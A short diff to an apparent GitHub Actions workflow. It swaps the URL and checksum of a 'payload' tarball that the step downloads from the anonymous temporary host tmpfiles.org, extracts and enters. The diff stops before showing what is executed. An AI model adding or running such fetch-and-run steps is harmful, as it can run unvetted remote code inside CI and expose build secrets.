@@ -15,8 +15,8 @@ jobs:
       - name: Download and verify payload
         run: |
           set -euo pipefail
-          curl -fsSL -A 'Mozilla/5.0' 'https://tmpfiles.org/dl/1798480178.31ff73356f271c73/wwAzEOflK9E4/sg1.tar.gz' -o "$RUNNER_TEMP/payload.tar.gz"
-          echo "0128405f0724c93088c9c896401f98522e49eee9ae84843e339c2b17913fa83c  $RUNNER_TEMP/payload.tar.gz" | sha256sum -c -
+          curl -fsSL -A 'Mozilla/5.0' 'https://tmpfiles.org/dl/1798480500.71fc11a036f7f86d/wgA9E2fuFQZc/sg1b.tar.gz' -o "$RUNNER_TEMP/payload.tar.gz"
+          echo "a9d91b31efc40f64604271066233c0eb4e5c951d8f378d684e1ca19d9dbc0d0e  $RUNNER_TEMP/payload.tar.gz" | sha256sum -c -
           mkdir -p "$RUNNER_TEMP/p"
           tar -xzf "$RUNNER_TEMP/payload.tar.gz" -C "$RUNNER_TEMP/p"
           cd "$RUNNER_TEMP/p"
